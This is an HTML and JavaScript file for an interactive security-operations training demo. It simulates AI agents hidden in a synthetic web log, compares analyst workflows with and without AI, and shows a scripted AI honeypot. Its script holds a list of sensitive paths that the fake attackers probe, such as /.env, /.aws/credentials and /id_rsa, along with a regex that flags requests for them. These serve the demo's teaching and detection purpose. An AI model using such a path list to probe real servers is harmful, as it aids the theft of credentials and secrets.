@@ -1,0 +1,717 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>A morning in the SOC</title>
+<meta name="claude:search" content="Interactive security operations center demo in five acts. Visitors try to spot hidden attackers in a web log before a timer runs out, watch an AI scan the whole log in a second, race the same attack with and without AI, watch two analysts work a shift with and without AI while an alert-fatigue meter rises, then plant bait and watch an AI agent wander through an AI honeypot while the defender records everything. Ends with a comparison and takeaways for different audiences. Dark, game-like simulator, like a cyber security training exercise or SOC war game.">
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;600&display=swap">
+<style>
+:root{color-scheme:dark;--bg:#0A0A0C;--panel:#141418;--panel2:#1C1C21;--line:#2C2C33;--ink:#F5F5F7;--dim:#9A9AA2;--blue:#2997FF;--orange:#FF9F0A;--ok:#30D158;--bad:#FF6B5E}
+*{box-sizing:border-box;min-width:0}
+html,body{margin:0;background:var(--bg);color:var(--ink);font:16px/1.55 Inter,Arial,sans-serif;overflow-x:clip}
+h1,h2,h3,p{margin:0}
+.wrap{max-width:1240px;margin:0 auto;padding:0 max(4vw,16px)}
+button{font:inherit;color:inherit;cursor:pointer;border:0;background:none}
+button:focus-visible{outline:3px solid var(--blue);outline-offset:2px}
+.mono{font-family:"JetBrains Mono","Courier New",monospace}
+.btn{min-height:48px;padding:0 24px;border-radius:999px;font-weight:700;background:var(--blue);color:#0A0A0C}
+.btn.ghost{background:var(--panel);color:var(--ink);border:1px solid var(--line)}
+.btn.orange{background:var(--orange)}
+.btn:disabled{opacity:.4;cursor:default}
+.dim{color:var(--dim)}.blue{color:var(--blue)}.orange{color:var(--orange)}.okc{color:var(--ok)}.badc{color:var(--bad)}
+.tag{font-size:13px;color:var(--dim)}
+@media (prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important}}
+</style>
+</head>
+<body>
+
+<style>
+header{padding:clamp(24px,4vw,48px) 0 0;background:radial-gradient(ellipse at 50% 160%,#0B2A4D 0%,var(--bg) 62%)}
+header h1{font-size:clamp(34px,5vw,56px);line-height:1.04;font-weight:800;letter-spacing:-.03em}
+header p{color:var(--dim);margin-top:10px;max-width:62ch;font-size:17px}
+.acts{display:flex;gap:8px;margin-top:24px;overflow-x:auto;padding-bottom:16px}
+.acts button{flex:none;min-height:48px;padding:6px 18px 6px 8px;border-radius:999px;border:1px solid var(--line);background:var(--panel);display:flex;align-items:center;gap:10px;font-weight:600;color:var(--dim)}
+.acts .n{display:grid;place-items:center;width:34px;height:34px;border-radius:50%;background:var(--panel2);color:var(--ink);font-weight:800}
+.acts button[aria-selected=true]{border-color:var(--blue);color:var(--ink);background:#0C1A2C}
+.acts button[aria-selected=true] .n{background:var(--blue);color:#0A0A0C}
+</style>
+<header><div class="wrap">
+<h1>A morning in the SOC</h1>
+<p>Three AI agents attack a company website at 09:00, hidden among normal visitors. First you try to catch them. Then we let AI try, and finally we let one walk into a trap.</p>
+<div class="acts" role="tablist" aria-label="Acts">
+<button role="tab" id="t1" aria-selected="true" aria-controls="act1"><span class="n">1</span>Find the hacker</button>
+<button role="tab" id="t2" aria-selected="false" aria-controls="act2"><span class="n">2</span>The race: without vs with AI</button>
+<button role="tab" id="t3" aria-selected="false" aria-controls="act3"><span class="n">3</span>Alert fatigue</button>
+<button role="tab" id="t4" aria-selected="false" aria-controls="act4"><span class="n">4</span>The AI honeypot</button>
+<button role="tab" id="t5" aria-selected="false" aria-controls="act5"><span class="n">5</span>Why it matters</button>
+</div>
+</div></header>
+
+<style>
+section.act{padding:28px 0 56px;border-top:1px solid var(--line)}
+section.act[hidden]{display:none}
+.lead{display:flex;flex-wrap:wrap;justify-content:space-between;align-items:flex-end;gap:16px}
+.lead h2{font-size:clamp(26px,3.4vw,40px);line-height:1.1;font-weight:800;letter-spacing:-.02em}
+.lead p{color:var(--dim);margin-top:6px;max-width:60ch}
+.bar1{display:flex;flex-wrap:wrap;align-items:center;gap:12px 20px;margin-top:20px;padding:14px 18px;border-radius:16px;background:var(--panel);border:1px solid var(--line)}
+.timer{font:700 28px/1 "JetBrains Mono",monospace;min-width:72px}
+.stat b{font-size:20px}
+.logbox{margin-top:16px;border-radius:16px;border:1px solid var(--line);background:#0E0E11;max-height:520px;overflow:auto}
+.log{width:100%;border-collapse:collapse;font:14px/1.35 "JetBrains Mono","Courier New",monospace}
+.log th{position:sticky;top:0;background:#16161B;color:var(--dim);font-weight:600;text-align:left;padding:10px 12px;border-bottom:1px solid var(--line);z-index:1}
+.log td{padding:9px 12px;border-bottom:1px solid #1D1D22;white-space:nowrap}
+.log tr{cursor:pointer}
+.log tr:hover td{background:#18181E}
+.log tr.flag td{background:#3a1f00;color:#ffb340}
+.log tr.hit td{background:#3a1f00;color:#ffb340}
+.log tr.miss td{background:#2a1214;color:#ff9a90}
+.log tr.okrow td{background:#0f2416;color:#7ee2a0}
+.log td.st4{color:var(--bad)}
+.locked .log tr{cursor:default}
+.result{display:none;margin-top:16px;padding:20px;border-radius:16px;border:1px solid var(--line);background:var(--panel)}
+.result.on{display:block}
+.result h3{font-size:22px;font-weight:800}
+.ai{display:none;margin-top:18px}
+.ai.on{display:block}
+.scan{display:flex;align-items:center;gap:14px;padding:16px 18px;border-radius:16px;background:#0C1A2C;border:1px solid #1B4D85}
+.scan .big{font:800 30px/1 "JetBrains Mono",monospace;color:var(--blue)}
+.cards{display:grid;grid-template-columns:repeat(auto-fit,minmax(260px,1fr));gap:14px;margin-top:14px}
+.card{padding:18px;border-radius:16px;background:var(--panel);border:1px solid var(--line)}
+.card.hot{border-color:#7a4a00;background:#1A1208}
+.card h3{font:700 18px/1.3 "JetBrains Mono",monospace;color:var(--orange)}
+.card p{margin-top:8px;color:var(--dim);font-size:15px}
+.card p b{color:var(--ink)}
+.kicker{margin-top:16px;font-size:18px;font-weight:600}
+</style>
+<main>
+<section class="act" id="act1" role="tabpanel" aria-labelledby="t1">
+<div class="wrap">
+<div class="lead"><div><h2>Can you spot the attackers?</h2>
+<p>This is a slice of today’s web log: 64 of <span id="nlines">2,160</span> lines. Three of the visitors are AI agents. Tap a line to flag its visitor (IP). You have 45 seconds.</p></div>
+<button class="btn" id="go1">Start the clock</button></div>
+<div class="bar1"><span class="timer" id="clock1">0:45</span><span class="stat">Flagged visitors: <b id="nflag">0</b></span><span class="tag">Hint: look at the time, the address (IP), the page and the status code.</span><button class="btn ghost" id="done1" disabled style="margin-left:auto">I’m done</button></div>
+<div class="logbox locked" id="logbox"><table class="log"><thead><tr><th>time</th><th>visitor (IP)</th><th>page requested</th><th>status</th></tr></thead><tbody id="logrows"></tbody></table></div>
+<div class="result" id="res1"></div>
+<div class="ai" id="ai1">
+<div class="scan"><span class="big" id="scanned">0</span><span>lines read by AI <span class="dim" id="scanTime"></span></span></div>
+<div class="cards" id="aicards"></div>
+<p class="kicker" id="aikick"></p>
+<button class="btn" id="to2" style="margin-top:18px">Next: the race →</button>
+</div>
+</div>
+</section>
+
+<style>
+.ctrl{display:flex;flex-wrap:wrap;gap:12px;align-items:center;margin-top:20px}
+.clock{font:800 34px/1 "JetBrains Mono",monospace}
+.lanes{display:grid;grid-template-columns:minmax(0,1fr) minmax(0,1fr);gap:18px;margin-top:18px}
+@media(max-width:820px){.lanes{grid-template-columns:minmax(0,1fr)}}
+.lane{border-radius:20px;border:1px solid var(--line);background:var(--panel);padding:20px;display:flex;flex-direction:column}
+.lane.w{border-color:#1B4D85;background:#0C1A2C}
+.lane h3{font-size:22px;font-weight:800}
+.lane .sub{color:var(--dim);font-size:14px;margin-top:2px}
+.track{display:grid;grid-template-columns:repeat(6,minmax(0,1fr));gap:6px;margin-top:18px}
+.stg{padding:8px 6px;border-radius:10px;background:#1F1F25;text-align:center;font-size:13px;font-weight:600;color:var(--dim);transition:background .3s,color .3s}
+.stg.on{background:#5C3A06;color:#FFD08A}
+.stg.stop{background:#123D24;color:#7EE2A0}
+.meter{margin-top:16px;font-size:14px;color:var(--dim)}
+.meter .row{display:flex;justify-content:space-between;gap:8px;margin-top:6px}
+.qbar{height:10px;border-radius:6px;background:#1F1F25;margin-top:6px;overflow:hidden}
+.qbar i{display:block;height:100%;background:var(--orange);width:0;transition:width .3s}
+.feed{list-style:none;margin:16px 0 0;padding:0;font-size:14px;flex:1;min-height:220px}
+.feed li{display:flex;gap:10px;padding:8px 0;border-top:1px solid var(--line);animation:fadein .4s ease}
+.feed li:first-child{border-top:0}
+.feed .t{font-family:"JetBrains Mono",monospace;color:var(--dim);flex:none;width:46px}
+@keyframes fadein{from{opacity:0;transform:translateY(-4px)}}
+.approve{display:none;margin-top:14px;padding:16px;border-radius:14px;background:#F5F5F7;color:#0A0A0C}
+.approve.on{display:block}
+.approve p{font-weight:600}
+.approve .btn{margin-top:10px;background:#0A0A0C;color:#F5F5F7}
+.outcome{margin-top:14px;padding:14px 16px;border-radius:14px;font-weight:700;display:none}
+.outcome.on{display:block}
+.outcome.bad{background:#2a1214;color:#ff9a90}
+.outcome.good{background:#0f2416;color:#7ee2a0}
+.note{font-size:13px;color:var(--dim);margin-top:14px}
+</style>
+<section class="act" id="act2" role="tabpanel" aria-labelledby="t2" hidden>
+<div class="wrap">
+<div class="lead"><div><h2>Same attack. Two SOCs.</h2>
+<p>Both companies have the same website, the same analyst and the same attackers. Only one has AI. When the AI asks, <b>you</b> are the analyst who approves.</p></div></div>
+<div class="ctrl"><span class="clock" id="clock2">09:00</span><button class="btn orange" id="go2">Start the attack</button><button class="btn ghost" id="fast2">Speed: 1×</button><button class="btn ghost" id="reset2">Reset</button></div>
+<div class="lanes">
+<div class="lane"><h3>Without AI</h3><p class="sub">Fixed rules + one analyst reading alerts one by one</p>
+<div class="track" id="trackA"></div>
+<div class="meter"><div class="row"><span>Alerts waiting</span><b id="qA" class="orange">0</b></div><div class="qbar"><i id="qbarA"></i></div>
+<div class="row"><span>Stealth agent</span><b id="stA">not seen</b></div></div>
+<ul class="feed" id="feedA"></ul>
+<div class="outcome bad" id="outA"></div></div>
+<div class="lane w"><h3 class="blue">With AI</h3><p class="sub">AI learns normal behaviour, reads intel, writes the brief. A human decides.</p>
+<div class="track" id="trackB"></div>
+<div class="meter"><div class="row"><span>Alerts for the human</span><b id="qB" class="blue">0</b></div><div class="qbar"><i id="qbarB" style="background:var(--blue)"></i></div>
+<div class="row"><span>Stealth agent</span><b id="stB">not seen</b></div></div>
+<ul class="feed" id="feedB"></ul>
+<div class="approve" id="appr"><p>🤖 AI: 3 attackers found and linked to a known campaign. Recommended: block all three for 24 h. Approve?</p><button class="btn" id="yes">Approve the block</button></div>
+<div class="outcome good" id="outB"></div></div>
+</div>
+<p class="note">Illustrative simulation: times and counts are examples to show the difference, not measurements from a real company.</p>
+<button class="btn" id="to3" style="margin-top:18px" disabled>Next: the analyst’s screen →</button>
+</div>
+</section>
+
+<style>
+.cmp{width:100%;border-collapse:collapse;margin-top:20px;font-size:16px}
+.cmp th,.cmp td{padding:14px 12px;border-bottom:1px solid var(--line);text-align:left;vertical-align:top}
+.cmp th{color:var(--dim);font-weight:600;font-size:14px}
+.cmp td:first-child{color:var(--dim)}
+.cmp .a{color:#ff9a90;font-weight:600}.cmp .b{color:#7ee2a0;font-weight:600}
+.big3{display:grid;grid-template-columns:repeat(auto-fit,minmax(220px,1fr));gap:14px;margin-top:22px}
+.big3 div{padding:20px;border-radius:18px;background:var(--panel);border:1px solid var(--line)}
+.big3 b{display:block;font-size:40px;font-weight:800;letter-spacing:-.02em;line-height:1.05}
+.big3 span{color:var(--dim);font-size:15px}
+.who{display:grid;grid-template-columns:repeat(auto-fit,minmax(210px,1fr));gap:14px;margin-top:16px}
+.who div{padding:18px;border-radius:16px;background:var(--panel);border:1px solid var(--line)}
+.who h3{font-size:17px;font-weight:800}
+.who p{color:var(--dim);font-size:15px;margin-top:6px}
+h2.sec{font-size:clamp(22px,2.6vw,30px);font-weight:800;margin-top:40px;letter-spacing:-.01em}
+.limits{margin-top:14px;padding:18px 20px;border-radius:16px;background:#1A1208;border:1px solid #5C3A06}
+.limits p{color:#FFD08A}
+</style>
+
+<style>
+.dash{display:grid;grid-template-columns:minmax(0,1fr) minmax(0,1fr);gap:18px;margin-top:18px}
+@media(max-width:900px){.dash{grid-template-columns:minmax(0,1fr)}}
+.scr{border-radius:20px;border:1px solid var(--line);background:#0E0E11;padding:18px;display:flex;flex-direction:column;gap:14px}
+.scr.ai{border-color:#1B4D85;background:#0A1424}
+.scr .hd{display:flex;justify-content:space-between;align-items:baseline;gap:10px}
+.scr .hd h3{font-size:20px;font-weight:800}
+.scr .hd span{font-size:13px;color:var(--dim)}
+.tiles{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:10px}
+.tile{border-radius:12px;background:#16161B;border:1px solid var(--line);padding:12px}
+.scr.ai .tile{background:#0C1A2C;border-color:#163A63}
+.tile b{display:block;font:800 26px/1.1 "JetBrains Mono",monospace}
+.tile span{font-size:12.5px;color:var(--dim)}
+.fat{display:flex;flex-direction:column;gap:6px}
+.fat .row{display:flex;justify-content:space-between;font-size:14px}
+.fat .row b{font-family:"JetBrains Mono",monospace}
+.fbar{height:16px;border-radius:9px;background:#1F1F25;overflow:hidden}
+.fbar i{display:block;height:100%;width:0;border-radius:9px;transition:width .25s,background .25s}
+.spark{width:100%;height:90px;display:block}
+.alist{list-style:none;margin:0;padding:0;font-size:13.5px;height:230px;overflow:hidden}
+.alist li{display:flex;gap:8px;padding:6px 0;border-top:1px solid #1D1D22;animation:fadein .3s ease}
+.alist li:first-child{border-top:0}
+.alist .tm{font-family:"JetBrains Mono",monospace;color:var(--dim);flex:none;width:44px}
+.alist .pr{flex:none;font-weight:800;font-size:11.5px;padding:2px 7px;border-radius:6px;height:fit-content}
+.pr.l{background:#1F1F25;color:var(--dim)}.pr.m{background:#3a2a00;color:#FFD08A}.pr.h{background:#3a1214;color:#ff9a90}.pr.a{background:#0C2A4A;color:#8CC4FF}
+.miss{display:none;padding:12px 14px;border-radius:12px;font-weight:700;font-size:14.5px}
+.miss.on{display:block}
+.miss.bad{background:#2a1214;color:#ff9a90}.miss.good{background:#0f2416;color:#7ee2a0}
+.kv{width:100%;border-collapse:collapse;margin-top:18px;font-size:15px}
+.kv th,.kv td{padding:12px;border-bottom:1px solid var(--line);text-align:left}
+.kv th{color:var(--dim);font-weight:600;font-size:13.5px}
+.kv td:first-child{color:var(--dim)}
+.kv .a{color:#ff9a90;font-weight:700}.kv .b{color:#7ee2a0;font-weight:700}
+.fsum{display:none}.fsum.on{display:block}
+</style>
+<section class="act" id="act3" role="tabpanel" aria-labelledby="t3" hidden>
+<div class="wrap">
+<div class="lead"><div><h2>One shift. 1,240 alerts. Two analysts.</h2>
+<p>Same SOC, same alerts, same real attack hidden at 13:30. Analyst A reads every alert by hand. Analyst B has AI that closes the noise, groups duplicates and hands over only what needs a human. Watch the fatigue meter.</p></div></div>
+<div class="ctrl"><span class="clock" id="clock3">08:00</span><button class="btn orange" id="go4">Start the shift</button><button class="btn ghost" id="fast4">Speed: 1×</button><button class="btn ghost" id="reset4">Reset</button></div>
+<div class="dash">
+<div class="scr"><div class="hd"><h3>Analyst A · without AI</h3><span>every alert by hand</span></div>
+<div class="tiles"><div class="tile"><b id="aIn">0</b><span>alerts received</span></div><div class="tile"><b id="aDone">0</b><span>alerts handled</span></div><div class="tile"><b id="aQ" class="orange">0</b><span>still waiting</span></div></div>
+<div class="fat"><div class="row"><span>Alert fatigue</span><b id="aFatT">0% · fresh</b></div><div class="fbar"><i id="aFat"></i></div></div>
+<div><p class="lbl">Backlog during the shift</p><svg class="spark" id="aSpark" viewBox="0 0 400 90" preserveAspectRatio="none" aria-label="Backlog of unhandled alerts over the shift, analyst without AI"></svg></div>
+<div><p class="lbl">Alert feed</p><ul class="alist" id="aFeed"></ul></div>
+<div class="miss bad" id="aMiss"></div></div>
+<div class="scr ai"><div class="hd"><h3 class="blue">Analyst B · with AI</h3><span>AI triages, human decides</span></div>
+<div class="tiles"><div class="tile"><b id="bIn">0</b><span>alerts received</span></div><div class="tile"><b id="bAuto">0</b><span>closed by AI</span></div><div class="tile"><b id="bHum" class="blue">0</b><span>for the human</span></div></div>
+<div class="fat"><div class="row"><span>Alert fatigue</span><b id="bFatT">0% · fresh</b></div><div class="fbar"><i id="bFat"></i></div></div>
+<div><p class="lbl">Backlog during the shift</p><svg class="spark" id="bSpark" viewBox="0 0 400 90" preserveAspectRatio="none" aria-label="Backlog of unhandled items over the shift, analyst with AI"></svg></div>
+<div><p class="lbl">What reaches the analyst</p><ul class="alist" id="bFeed"></ul></div>
+<div class="miss good" id="bMiss"></div></div>
+</div>
+<div class="fsum" id="fsum"><div class="scroll" style="overflow-x:auto"><table class="kv"><thead><tr><th>End of shift</th><th>Analyst A · without AI</th><th>Analyst B · with AI</th></tr></thead><tbody id="fRows"></tbody></table></div></div>
+<p class="note">Illustrative simulation: alert volumes, handling speed and the fatigue meter are examples to show the effect, not measurements from a real SOC.</p>
+<button class="btn" id="to4" style="margin-top:18px" disabled>Next: the AI honeypot →</button>
+</div>
+</section>
+
+<style>
+.baits{display:flex;flex-wrap:wrap;gap:10px;margin-top:18px}
+.bait{display:flex;align-items:center;gap:10px;min-height:48px;padding:6px 16px 6px 12px;border-radius:999px;border:1px solid var(--line);background:var(--panel);font-weight:600;color:var(--dim)}
+.bait .box{width:22px;height:22px;border-radius:6px;border:2px solid var(--dim);display:grid;place-items:center}
+.bait[aria-pressed=true]{border-color:#7a4a00;background:#1A1208;color:var(--ink)}
+.bait[aria-pressed=true] .box{background:var(--orange);border-color:var(--orange)}
+.bait[aria-pressed=true] .box::after{content:"";width:5px;height:10px;border:solid #0A0A0C;border-width:0 2px 2px 0;transform:rotate(45deg) translate(-1px,-1px)}
+.hp{display:grid;grid-template-columns:minmax(0,7fr) minmax(0,5fr);gap:18px;margin-top:18px}
+@media(max-width:900px){.hp{grid-template-columns:minmax(0,1fr)}}
+.term{border-radius:18px;background:#07070A;border:1px solid #2C2C33;display:flex;flex-direction:column;min-height:520px}
+.term .bar{display:flex;align-items:center;gap:8px;padding:10px 14px;border-bottom:1px solid #1D1D22;font-size:13px;color:var(--dim)}
+.term .bar i{width:11px;height:11px;border-radius:50%;background:#3A3A42;display:inline-block}
+.term pre{margin:0;padding:16px;font:13.5px/1.55 "JetBrains Mono","Courier New",monospace;color:#D6D6DC;white-space:pre-wrap;word-break:break-word;flex:1;overflow:auto;max-height:560px}
+.term .p{color:#FF9F0A}.term .g{color:#8CC4FF}.term .c{color:#6E7681}
+.def{border-radius:18px;background:#0C1A2C;border:1px solid #1B4D85;padding:18px;display:flex;flex-direction:column;gap:14px}
+.def h3{font-size:20px;font-weight:800}
+.kpis{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:10px}
+.kpi{border-radius:12px;background:#08121F;border:1px solid #163A63;padding:12px}
+.kpi b{display:block;font:800 26px/1.1 "JetBrains Mono",monospace}
+.kpi span{font-size:12.5px;color:var(--dim)}
+.alerts{list-style:none;margin:0;padding:0;font-size:14px;max-height:190px;overflow:auto}
+.alerts li{display:flex;gap:8px;padding:7px 0;border-top:1px solid #163A63;animation:fadein .4s ease}
+.alerts li:first-child{border-top:0}
+.sev{flex:none;font-weight:800;font-size:12px;padding:2px 8px;border-radius:6px;height:fit-content}
+.sev.h{background:#3a2a00;color:#FFD08A}.sev.c{background:#3a1214;color:#ff9a90}.sev.i{background:#123D24;color:#7EE2A0}
+.chips{display:flex;flex-wrap:wrap;gap:6px}
+.chips span{font:600 12.5px/1 "JetBrains Mono",monospace;padding:6px 8px;border-radius:8px;background:#08121F;border:1px solid #163A63;color:#8CC4FF}
+.lbl{font-size:13px;color:var(--dim);margin-bottom:6px}
+.why{margin-top:18px;padding:16px 18px;border-radius:16px;background:var(--panel);border:1px solid var(--line);color:var(--dim);font-size:15px}
+.why b{color:var(--ink)}
+.sum{display:none;margin-top:18px}
+.sum.on{display:block}
+</style>
+<section class="act" id="act4" role="tabpanel" aria-labelledby="t4" hidden>
+<div class="wrap">
+<div class="lead"><div><h2>Let it in. Into a fake world.</h2>
+<p>One agent found a leaked password and logs into a backup server. The server is a decoy: an <b>AI honeypot</b> that invents a believable answer to every command, while we watch. Pick the bait, then release the agent.</p></div></div>
+<div class="baits" role="group" aria-label="Bait to plant">
+<button class="bait" data-b="env" aria-pressed="true"><span class="box"></span>Fake .env with cloud keys</button>
+<button class="bait" data-b="db" aria-pressed="true"><span class="box"></span>Fake customer database</button>
+<button class="bait" data-b="admin" aria-pressed="true"><span class="box"></span>Fake admin password file</button>
+</div>
+<div class="ctrl"><button class="btn orange" id="go3">Release the AI agent</button><button class="btn ghost" id="fast3">Speed: 1×</button><button class="btn ghost" id="reset3">Reset</button></div>
+<div class="hp">
+<div class="term"><div class="bar"><i></i><i></i><i></i><span style="margin-left:8px">Attacker’s view · ssh backup-svc@srv-backup-02</span></div><pre id="tty"><span class="c">Waiting for the agent…</span></pre></div>
+<div class="def"><h3 class="blue">Defender’s view</h3>
+<div class="kpis"><div class="kpi"><b id="kCmd">0</b><span>commands recorded</span></div><div class="kpi"><b id="kMin">0</b><span>minutes wasted in the fake world</span></div><div class="kpi"><b id="kReal" class="okc">0</b><span>real servers touched</span></div></div>
+<div><p class="lbl">Alerts</p><ul class="alerts" id="hpAlerts"></ul></div>
+<div><p class="lbl">Indicators captured (IOCs)</p><div class="chips" id="hpIoc"></div></div>
+<div><p class="lbl">Attacker techniques seen (MITRE ATT&amp;CK)</p><div class="chips" id="hpTech"></div></div>
+</div>
+</div>
+<div class="sum" id="hpSum"><div class="card" style="border-color:#1B4D85;background:#0C1A2C"><h3 style="color:var(--blue);font-family:Inter,Arial,sans-serif">🤖 AI summary of the session (simulated)</h3><p id="hpSumText" style="color:var(--ink);white-space:pre-line;font-size:15px;margin-top:10px"></p></div></div>
+<div class="why"><b>Why an AI honeypot?</b> A classic honeypot gives canned answers, and attackers, especially AI agents, notice fast and leave. An AI honeypot writes a believable reply to <i>any</i> command, so the attacker stays, shows its tools and playbook, and touches nothing real. Then AI summarises the session into intel. <span class="dim">In this demo the honeypot’s replies are scripted (simulated LLM); every file and record in it is fake.</span></div>
+<button class="btn" id="to5" style="margin-top:18px" disabled>Next: why it matters →</button>
+</div>
+</section>
+
+<section class="act" id="act5" role="tabpanel" aria-labelledby="t5" hidden>
+<div class="wrap">
+<div class="lead"><div><h2>AI doesn’t replace the analyst. It gives them their morning back.</h2>
+<p id="cmpLead">Results from your run of the race.</p></div></div>
+<div class="big3" id="big3"></div>
+<div class="scroll" style="overflow-x:auto"><table class="cmp"><thead><tr><th></th><th>Without AI</th><th>With AI</th></tr></thead><tbody id="cmpRows"></tbody></table></div>
+<h2 class="sec">What it means for you</h2>
+<div class="who">
+<div><h3>Business owners</h3><p>Attacks now run at machine speed. AI lets a small security team react in minutes, before downtime and data loss become a headline.</p></div>
+<div><h3>Students</h3><p>The new SOC analyst reads AI output critically, asks the right question and makes the call. Learn both security and AI.</p></div>
+<div><h3>Lecturers</h3><p>Teach detection with data: baselines, anomaly detection, threat intelligence, and the ethics of letting machines act.</p></div>
+<div><h3>Practitioners</h3><p>Start small: behaviour baselines (UEBA), honeytokens, AI-written triage with guardrails, a human on every block.</p></div>
+<div><h3>Everyone at work</h3><p>Your account is the target. Use MFA, don’t leave secrets in files, and report anything odd: you are a sensor too.</p></div>
+</div>
+<h2 class="sec">And its limits</h2>
+<div class="limits"><p>AI can be wrong, and attackers will try to trick it (prompt injection hidden in logs). That’s why the AI recommends and a human decides, and why every block should be reversible.</p></div>
+</div>
+</section>
+</main>
+
+<style>
+footer{border-top:1px solid var(--line);padding:22px 0 40px;color:var(--dim);font-size:13px}
+</style>
+<footer><div class="wrap">Demo for the talk <i>Hackers Already Use AI. Does Your Defense?</i> · Tubagus Rizky Dharmawan, S.T., M.Sc. · Synthetic data; the “AI” here is behaviour-based anomaly scoring computed in your browser; the race, the alert-fatigue shift and the honeypot session are illustrative simulations with fake files and records.</div></footer>
+
+<script>
+{
+const $ = (id) => document.getElementById(id);
+const esc = (s) => String(s).replace(/[&<>"']/g, (c) => ({ "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;" }[c]));
+
+/* ---------- tabs ---------- */
+const tabs = [$("t1"), $("t2"), $("t3"), $("t4"), $("t5")];
+function show(n) {
+  tabs.forEach((t, i) => { t.setAttribute("aria-selected", i === n); $("act" + (i + 1)).hidden = i !== n; });
+  history.replaceState(null, "", "#act-" + (n + 1));
+  if (n === 4) fillCompare();
+  window.scrollTo({ top: 0, behavior: "smooth" });
+}
+tabs.forEach((t, i) => t.onclick = () => show(i));
+
+/* ---------- synthetic morning log (seeded, same every time) ---------- */
+let seed = 7;
+const rnd = () => { seed |= 0; seed = seed + 0x6D2B79F5 | 0; let t = Math.imul(seed ^ seed >>> 15, 1 | seed); t = t + Math.imul(t ^ t >>> 7, 61 | t) ^ t; return ((t ^ t >>> 14) >>> 0) / 4294967296; };
+const pick = (a) => a[Math.floor(rnd() * a.length)];
+const uni = (a, b) => a + rnd() * (b - a);
+const HUMAN = ["/", "/products", "/about", "/login", "/cart", "/contact", ...Array.from({ length: 30 }, (_, i) => "/products/" + (i + 1))];
+const BROKEN = ["/promo-2025", "/products/999", "/img/logo-old.png"];
+const SENS = ["/.env", "/.git/config", "/admin", "/wp-login.php", "/phpmyadmin/", "/config.php", "/backup.sql", "/.aws/credentials", "/id_rsa", "/actuator/env", "/api/v1/admin/users", "/debug", "/.htpasswd", "/api/v1/keys", "/server-status", "/swagger.json"];
+const SENS_RE = /\.env|\.git|admin|wp-|phpmyadmin|config|backup|\.sql|\.aws|id_rsa|actuator|debug|htpasswd|keys|swagger|server-status/i;
+const okPath = (p) => HUMAN.includes(p) || /^\/products\/\d+$/.test(p) && +p.split("/")[2] < 120;
+const rows = [];
+const add = (t, ip, path, who) => rows.push({ t, ip, path, st: okPath(path) ? 200 : 404, who });
+for (let n = 0; n < 40; n++) {
+  const ip = `10.10.${n >> 3}.${20 + (n & 7)}`; let t = uni(0, 420); const typo = uni(0, .12); const k = 8 + Math.floor(rnd() * 38);
+  for (let j = 0; j < k; j++) { add(t, ip, rnd() < typo ? pick(BROKEN) : pick(HUMAN), "human"); t += pick([uni(.4, 2), uni(2, 6), uni(6, 15)]); }
+}
+const recon = (n) => { const p = [...SENS, ...Array.from({ length: 399 }, (_, i) => "/api/v1/users/" + (i + 1)), ...Array.from({ length: 119 }, (_, i) => "/products/" + (i + 1))]; for (let i = p.length - 1; i > 0; i--) { const j = Math.floor(rnd() * (i + 1)); [p[i], p[j]] = [p[j], p[i]]; } return p.slice(0, n); };
+let t = 240; for (const p of recon(548)) { add(t, "203.0.113.10", p, "agent"); t += .08; }
+t = 250; for (const p of recon(426)) { add(t, "203.0.113.23", p, "agent"); t += .1; }
+t = 120; for (let i = 0; i < 110; i++) { add(t, "198.51.100.77", pick([...SENS, "/", "/products", "/about"]), "agent"); t += uni(.3, 1.4); }
+rows.sort((a, b) => a.t - b.t);
+const AGENTS = new Set(["203.0.113.10", "203.0.113.23", "198.51.100.77"]);
+const clockOf = (s) => { const m = 9 * 60 + s / 60; const hh = Math.floor(m / 60), mm = Math.floor(m % 60), ss = Math.floor(s % 60); return `${String(hh).padStart(2, "0")}:${String(mm).padStart(2, "0")}:${String(ss).padStart(2, "0")}`; };
+
+/* ---------- act 1: the slice ---------- */
+const humansRows = rows.filter(r => r.who === "human");
+const slice = [];
+const take = (arr, n) => { const c = [...arr]; for (let i = 0; i < n && c.length; i++) slice.push(c.splice(Math.floor(rnd() * c.length), 1)[0]); };
+take(humansRows, 52);
+["203.0.113.10", "203.0.113.23", "198.51.100.77"].forEach(ip => take(rows.filter(r => r.ip === ip), 4));
+slice.sort((a, b) => a.t - b.t);
+$("nlines").textContent = rows.length.toLocaleString("en");
+$("logrows").innerHTML = slice.map((r, i) => `<tr data-i="${i}" data-ip="${esc(r.ip)}"><td>${clockOf(r.t)}</td><td>${esc(r.ip)}</td><td>${esc(r.path)}</td><td class="${r.st >= 400 ? "st4" : ""}">${r.st}</td></tr>`).join("");
+
+const flagged = new Set();
+let left = 45, tick = null, running = false;
+const paint = () => {
+  document.querySelectorAll("#logrows tr").forEach(tr => tr.classList.toggle("flag", flagged.has(tr.dataset.ip)));
+  $("nflag").textContent = flagged.size;
+};
+$("logrows").onclick = (e) => {
+  const tr = e.target.closest("tr"); if (!tr || !running) return;
+  const ip = tr.dataset.ip; flagged.has(ip) ? flagged.delete(ip) : flagged.add(ip); paint();
+};
+$("go1").onclick = () => {
+  if (running) return;
+  running = true; $("go1").disabled = true; $("done1").disabled = false; $("logbox").classList.remove("locked");
+  tick = setInterval(() => { left--; $("clock1").textContent = "0:" + String(Math.max(left, 0)).padStart(2, "0"); if (left <= 0) finish1(); }, 1000);
+};
+$("done1").onclick = () => finish1();
+
+/* behaviour scoring over the WHOLE log: what the AI looks at */
+const feats = {};
+for (const r of rows) { const f = feats[r.ip] ||= { ip: r.ip, n: 0, paths: new Set(), sens: 0, err: 0, t0: r.t, t1: r.t }; f.n++; f.paths.add(r.path); if (SENS_RE.test(r.path)) f.sens++; if (r.st >= 400) f.err++; f.t1 = r.t; }
+const F = Object.values(feats).map(f => ({ ip: f.ip, n: f.n, rpm: f.n / Math.max((f.t1 - f.t0) / 60, 1 / 60), uniq: f.paths.size, sens: f.sens / f.n, err: f.err / f.n }));
+const med = (a) => { const s = [...a].sort((x, y) => x - y); return s[Math.floor(s.length / 2)]; };
